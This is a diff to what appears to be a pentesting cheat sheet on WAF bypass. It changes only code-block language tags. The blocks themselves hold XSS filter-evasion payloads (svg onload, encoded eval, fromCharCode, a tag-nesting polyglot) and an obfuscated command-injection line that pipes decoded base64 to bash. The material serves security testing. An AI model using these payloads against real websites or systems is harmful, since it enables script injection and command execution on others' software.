@@ -40,49 +40,49 @@ WAF bypass exploits differences between the firewall's interpretation of a reque
 <summary>XSS WAF Bypass</summary>
 
 {% code title="No space tag" overflow="wrap" %}
-```text
+```html
 <svg/onload=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Mixed case event handler" overflow="wrap" %}
-```text
+```html
 <img src=x oNeRrOr=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Template literal bypass" overflow="wrap" %}
-```text
+```html
 <script>alert`1`</script>
 ```
 {% endcode %}
 
 {% code title="Unicode escape in JS" overflow="wrap" %}
-```text
+```html
 <script>\u0061lert(1)</script>
 ```
 {% endcode %}
 
 {% code title="Base64 eval bypass" overflow="wrap" %}
-```text
+```html
 <script>eval(atob("YWxlcnQoMSk="))</script>
 ```
 {% endcode %}
 
 {% code title="fromCharCode bypass" overflow="wrap" %}
-```text
+```html
 <img src=x onerror="eval(String.fromCharCode(97,108,101,114,116,40,49,41))">
 ```
 {% endcode %}
 
 {% code title="SVG animate event" overflow="wrap" %}
-```text
+```html
 <svg><animate onbegin=alert(1) attributeName=x></svg>
 ```
 {% endcode %}
 
 {% code title="Tag nesting polyglot" overflow="wrap" %}
-```text
+```html
 <math><mtext><table><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=1>">
 ```
 {% endcode %}
@@ -184,7 +184,7 @@ $(printf '\x69\x64')
 {% endcode %}
 
 {% code title="Base64 decode and execute" overflow="wrap" %}
-```text
+```bash
 base64 -d <<< "aWQ=" | bash
 ```
 {% endcode %}
